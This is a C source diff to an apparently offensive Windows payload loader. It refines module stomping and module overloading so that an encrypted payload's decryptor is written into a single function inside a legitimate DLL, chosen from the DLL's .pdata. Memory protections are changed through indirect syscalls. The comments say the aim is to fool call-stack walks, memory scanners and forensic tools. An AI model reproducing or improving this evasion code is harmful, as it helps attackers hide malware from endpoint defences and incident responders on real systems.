@@ -51,10 +51,90 @@ static void DecodeDllName(BYTE idx, WCHAR* buf) {
     buf[len] = L'\0';
 }
 
+/* FindStompSite
+ *
+ * Returns the in-image address where a blob of dwRequired bytes is placed.
+ *
+ * .pdata (IMAGE_DIRECTORY_ENTRY_EXCEPTION) describes every non-leaf function
+ * of the host as a RUNTIME_FUNCTION (begin/end RVA + unwind RVA).  Landing the
+ * decryptor inside one of those — instead of at a section start — keeps its
+ * RIP covered by a coherent unwind entry, so a call-stack walk resolves a
+ * legitimate module + function for that frame, and the dirtied span is one
+ * function rather than the whole .text.
+ *
+ * Entries with (UnwindData & 1) are chained/hot-patch records that do not
+ * describe a real frame; EndAddress == 0 ("runs to end of section") is
+ * skipped too.  The largest qualifying function wins.
+ *
+ * Fallback (no .pdata, or nothing big enough): first executable section with
+ * room at offset 0 — the pre-.pdata behaviour.
+ */
+static PVOID FindStompSite(PBYTE pBase, SIZE_T dwRequired)
+{
+    PIMAGE_DOS_HEADER     pDos     = (PIMAGE_DOS_HEADER)pBase;
+    PIMAGE_SECTION_HEADER pSection = NULL;
+
+    if (pDos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+
+    PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)(pBase + pDos->e_lfanew);
+    if (pNt->Signature != IMAGE_NT_SIGNATURE) return NULL;
+
+    const IMAGE_DATA_DIRECTORY* pExc =
+        &pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION];
+
+    PIMAGE_RUNTIME_FUNCTION_ENTRY pFn        = NULL;
+    DWORD                         entryCount = 0;
+
+    if (pExc->VirtualAddress && pExc->Size >= sizeof(IMAGE_RUNTIME_FUNCTION_ENTRY)) {
+        pFn        = (PIMAGE_RUNTIME_FUNCTION_ENTRY)(pBase + pExc->VirtualAddress);
+        entryCount = pExc->Size / sizeof(IMAGE_RUNTIME_FUNCTION_ENTRY);
+    }
+
+    DWORD bestBegin = 0;
+    DWORD bestSize  = 0;
+
+    for (DWORD i = 0; i < entryCount; i++) {
+        if (pFn[i].UnwindData & 1) continue;                        /* chained record */
+        if (pFn[i].EndAddress <= pFn[i].BeginAddress) continue;     /* malformed / to-EOF */
+
+        DWORD fnSize = pFn[i].EndAddress - pFn[i].BeginAddress;
+        if (fnSize < dwRequired) continue;
+        if ((SIZE_T)pFn[i].BeginAddress + fnSize > pNt->OptionalHeader.SizeOfImage) continue;
+        if (fnSize > bestSize) {
+            bestSize  = fnSize;
+            bestBegin = pFn[i].BeginAddress;
+        }
+    }
+
+    if (bestSize) {
+        /* .pdata of a patched image must never hand us a data address — accept
+         * the winner only if its RVA lands inside an executable section. */
+        pSection = IMAGE_FIRST_SECTION(pNt);
+        for (int j = 0; j < pNt->FileHeader.NumberOfSections; j++) {
+            DWORD va = pSection[j].VirtualAddress;
+            if (bestBegin < va || bestBegin - va >= pSection[j].Misc.VirtualSize) continue;
+            if (pSection[j].Characteristics & IMAGE_SCN_MEM_EXECUTE)
+                return pBase + bestBegin;
+            break;
+        }
+    }
+
+    /* Fallback: first executable section large enough, at offset 0 */
+    pSection = IMAGE_FIRST_SECTION(pNt);
+    for (int j = 0; j < pNt->FileHeader.NumberOfSections; j++) {
+        if ((pSection[j].Characteristics & IMAGE_SCN_MEM_EXECUTE) &&
+             pSection[j].Misc.VirtualSize >= dwRequired) {
+            return pBase + pSection[j].VirtualAddress;
+        }
+    }
+    return NULL;
+}
+
 /* ModuleStomp_Alloc
  *
- * Loads the three DLLs identified by dll_indices and overwrites the first
- * executable section large enough to hold dwSize bytes.
+ * Loads the three DLLs identified by dll_indices and overwrites dwRequired
+ * bytes at the site picked by FindStompSite() — normally one function inside
+ * the host's .pdata, not a whole section.
  *
  * Original bytes are saved in a VirtualAlloc'd buffer (*ppOriginalBytes) so
  * the caller can restore them after the payload is wiped.  Restoration:
@@ -69,10 +149,10 @@ static void DecodeDllName(BYTE idx, WCHAR* buf) {
  *   - Forensic artifact: a memory scanner sees a DLL's .text section full of
  *     zeros rather than valid code — an obvious anomaly.
  */
-PVOID ModuleStomp_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
+PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
                         PVOID* ppOriginalBytes, SIZE_T* pOriginalBytesSz)
 {
-    if (dwSize == 0) return NULL;
+    if (dwRequired == 0) return NULL;
 
     /* Initialise caller-supplied out-params to safe defaults */
     if (ppOriginalBytes)  *ppOriginalBytes  = NULL;
@@ -111,35 +191,28 @@ PVOID ModuleStomp_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
         PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)(pBase + pDos->e_lfanew);
         if (pNt->Signature != IMAGE_NT_SIGNATURE) continue;
 
-        PIMAGE_SECTION_HEADER pSection = IMAGE_FIRST_SECTION(pNt);
-        PVOID pTargetMem = NULL;
-
-        for (int j = 0; j < pNt->FileHeader.NumberOfSections; j++) {
-            if ((pSection[j].Characteristics & IMAGE_SCN_MEM_EXECUTE) &&
-                 pSection[j].Misc.VirtualSize >= dwSize) {
-                pTargetMem = pBase + pSection[j].VirtualAddress;
-                break;
-            }
-        }
-
+        PVOID pTargetMem = FindStompSite(pBase, dwRequired);
         if (!pTargetMem) continue;
 
         /* ----------------------------------------------------------------
-         * Save the original .text bytes BEFORE stomping.
+         * Save the original bytes BEFORE stomping.
          *
          * If VirtualAlloc fails (extremely rare), we still proceed without
          * the save — restoration will be skipped in Stub.cpp (NULL check).
          * ---------------------------------------------------------------- */
         PVOID pSaveBuf = NULL;
         if (pVirtAlloc)
-            pSaveBuf = pVirtAlloc(NULL, dwSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            pSaveBuf = pVirtAlloc(NULL, dwRequired, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
         if (pSaveBuf)
-            custom_memcpy(pSaveBuf, pTargetMem, dwSize);
+            custom_memcpy(pSaveBuf, pTargetMem, dwRequired);
 
-        /* Flip .text section: RX → RW to allow payload write */
+        /* Flip the host function: RX → RW to allow the decryptor write.
+         * pTargetMem is function-aligned, not page-aligned — the kernel rounds
+         * the base down and writes it back through the pointer, so pBase2 is a
+         * throwaway.  pTargetMem stays intact for the caller/memset below. */
         DWORD  dwOld      = 0;
         PVOID  pBase2     = pTargetMem;
-        SIZE_T regionSize = dwSize;
+        SIZE_T regionSize = dwRequired;
 
 		SetSyscallParams(dwSsn, pTrampoline);
         NTSTATUS st = Sys_NtProtect((HANDLE)-1, &pBase2, &regionSize,PAGE_READWRITE, &dwOld);
@@ -151,12 +224,12 @@ PVOID ModuleStomp_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
             continue;
         }
 
-        /* Zero the region; caller will copy the payload in next */
-        custom_memset(pTargetMem, 0, dwSize);
+        /* Zero the region; caller will copy the decryptor in next */
+        custom_memset(pTargetMem, 0, dwRequired);
 
         /* Hand save buffer to caller */
         if (ppOriginalBytes)  *ppOriginalBytes  = pSaveBuf;
-        if (pOriginalBytesSz) *pOriginalBytesSz = dwSize;
+        if (pOriginalBytesSz) *pOriginalBytesSz = dwRequired;
 
         return pTargetMem;
     }
@@ -170,12 +243,15 @@ PVOID ModuleStomp_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
  * and is NOT registered in PEB LDR — DllMain is never called.
  * Memory forensics tools see it as a legitimately loaded image, not an anonymous
  * allocation.  COW semantics ensure the on-disk file is never modified.
+ *
+ * Write target comes from the same FindStompSite() used by stomping (largest
+ * non-chained .pdata function that fits dwRequired).
  */
-PVOID ModuleOverload_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
+PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
                            PVOID* ppOriginalBytes, SIZE_T* pOriginalBytesSz,
                            PVOID* ppViewBase)
 {
-    if (dwSize == 0) return NULL;
+    if (dwRequired == 0) return NULL;
 
     if (ppOriginalBytes)  *ppOriginalBytes  = NULL;
     if (pOriginalBytesSz) *pOriginalBytesSz = 0;
@@ -236,44 +312,27 @@ PVOID ModuleOverload_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
         pNtClose(hSection);
         if (!NT_SUCCESS(st) || !pBase) continue;
 
-        /* Walk PE sections to find a large enough executable section */
-        PIMAGE_DOS_HEADER pDos = (PIMAGE_DOS_HEADER)pBase;
-        if (pDos->e_magic != IMAGE_DOS_SIGNATURE) {
-            pNtUnmapViewOfSection((HANDLE)-1, pBase);
-            continue;
-        }
-        PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)((PBYTE)pBase + pDos->e_lfanew);
-        if (pNt->Signature != IMAGE_NT_SIGNATURE) {
-            pNtUnmapViewOfSection((HANDLE)-1, pBase);
-            continue;
-        }
-
-        PIMAGE_SECTION_HEADER pSection = IMAGE_FIRST_SECTION(pNt);
-        PVOID pTargetMem = NULL;
-        for (int j = 0; j < pNt->FileHeader.NumberOfSections; j++) {
-            if ((pSection[j].Characteristics & IMAGE_SCN_MEM_EXECUTE) &&
-                 pSection[j].Misc.VirtualSize >= dwSize) {
-                pTargetMem = (PBYTE)pBase + pSection[j].VirtualAddress;
-                break;
-            }
-        }
-
+        /* FindStompSite also validates the PE headers (DOS/NT signature) */
+        PVOID pTargetMem = FindStompSite((PBYTE)pBase, dwRequired);
         if (!pTargetMem) {
             pNtUnmapViewOfSection((HANDLE)-1, pBase);
             continue;
         }
 
-        /* Save original .text bytes before overwriting */
+        /* Save original bytes before overwriting */
         PVOID pSaveBuf = NULL;
         if (pVirtAlloc)
-            pSaveBuf = pVirtAlloc(NULL, dwSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+            pSaveBuf = pVirtAlloc(NULL, dwRequired, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
         if (pSaveBuf)
-            custom_memcpy(pSaveBuf, pTargetMem, dwSize);
+            custom_memcpy(pSaveBuf, pTargetMem, dwRequired);
 
-        /* Flip .text: RX → RW (COW — private pages created, backing file unchanged) */
+        /* Flip the host function: RX → RW (COW — private pages created, backing
+         * file unchanged).  pTargetMem is function-aligned, not page-aligned:
+         * the kernel rounds pBase2 down and writes it back, so pBase2 is a
+         * throwaway and pTargetMem stays the real write target. */
         DWORD  dwOld      = 0;
         PVOID  pBase2     = pTargetMem;
-        SIZE_T regionSize = dwSize;
+        SIZE_T regionSize = dwRequired;
         SetSyscallParams(dwSsn, pTrampoline);
         st = Sys_NtProtect((HANDLE)-1, &pBase2, &regionSize, PAGE_READWRITE, &dwOld);
 
@@ -283,10 +342,10 @@ PVOID ModuleOverload_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
             continue;
         }
 
-        custom_memset(pTargetMem, 0, dwSize);
+        custom_memset(pTargetMem, 0, dwRequired);
 
         if (ppOriginalBytes)  *ppOriginalBytes  = pSaveBuf;
-        if (pOriginalBytesSz) *pOriginalBytesSz = dwSize;
+        if (pOriginalBytesSz) *pOriginalBytesSz = dwRequired;
         if (ppViewBase)       *ppViewBase        = pBase;
 
         return pTargetMem;
